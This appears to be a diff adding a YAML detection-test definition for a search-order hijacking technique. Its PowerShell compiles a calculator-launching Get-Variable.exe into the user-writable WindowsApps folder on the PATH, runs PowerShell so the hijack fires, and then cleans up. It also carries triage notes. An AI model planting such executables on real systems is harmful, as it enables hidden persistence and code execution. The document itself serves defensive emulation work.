@@ -1,0 +1,73 @@
+attack_technique: T1574.008
+display_name: 'Hijack Execution Flow: Path Interception by Search Order Hijacking'
+tactics:
+  - execution
+  - stealth
+description: Adversaries place programs where the search order finds them before the intended ones (current folder,
+  PATH entries, user-writable folders), so legitimate launches run their code.
+defenses:
+  - Monitoring new executables in PATH folders such as WindowsApps.
+tests:
+  - id: 8e1fac6a-0508-42eb-9ff1-b8bd29e893be
+    name: Get-Variable.exe planted in WindowsApps on the PATH
+    description: Compiles a program named Get-Variable.exe into %LOCALAPPDATA%\Microsoft\WindowsApps, a user-writable
+      folder on the PATH, so a PowerShell session that resolves Get-Variable as an application runs it (it starts
+      the calculator); then starts PowerShell.
+    source:
+      type: art
+      art_guid: 1561de08-0b4b-498e-8261-e922f3494aae
+      art_name: powerShell Persistence via hijacking default modules - Get-Variable.exe
+      changes: The source comes from the hash-pinned manifest; PowerShell is started with a command and exits (ART
+        starts an interactive PowerShell that waits forever); runs only when no Get-Variable.exe is there; success
+        checks the program was planted on the PATH, and the output says whether PowerShell ran it; cleanup deletes
+        it and stops only calculators the test started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1574-008-calc-cs
+      - check: if ((Test-Path "$env:LOCALAPPDATA\Microsoft\WindowsApps\Get-Variable.exe") -or -not (Test-Path "$env:WINDIR\Microsoft.NET\Framework64\v4.0.30319\csc.exe"))
+          { exit 1 } else { exit 0 }
+        shell: powershell
+        description: csc.exe is present and no Get-Variable.exe is in WindowsApps
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1574.008-calc.txt"
+        & "$env:WINDIR\Microsoft.NET\Framework64\v4.0.30319\csc.exe" /nologo /out:"$env:LOCALAPPDATA\Microsoft\WindowsApps\Get-Variable.exe" "#{tool:art-t1574-008-calc-cs}"
+        if (-not (Test-Path "$env:LOCALAPPDATA\Microsoft\WindowsApps\Get-Variable.exe")) { exit 1 }
+        Write-Output "Planted $env:LOCALAPPDATA\Microsoft\WindowsApps\Get-Variable.exe; PATH resolves: $((Get-Command Get-Variable.exe -ErrorAction SilentlyContinue).Source)"
+        powershell.exe -NoProfile -Command "Get-Variable -Name PSVersionTable | Out-Null"
+        $n = 0
+        for ($i = 0; $i -lt 10; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1574.008-calc.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        Write-Output "Calculator started by the hijack: $($n -gt 0)"
+        exit 0
+    success_criteria: Get-Variable.exe sits in WindowsApps and resolves on the PATH.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1574.008-calc.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:LOCALAPPDATA\Microsoft\WindowsApps\Get-Variable.exe" -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "$env:LOCALAPPDATA\Microsoft\WindowsApps\Get-Variable.exe") { exit 1 }
+        if (-not (Test-Path "$env:TEMP\simtest-T1574.008-calc.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1574.008-calc.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1574.008-calc.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: Executables named after PowerShell cmdlets (Get-*.exe, Set-*.exe) in PATH folders, especially WindowsApps,
+        and processes started from them by powershell.exe.
+      false_positives: None expected; nothing legitimate names executables after cmdlets.
+    references:
+      - https://attack.mitre.org/techniques/T1574/008/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1574.008/T1574.008.yaml
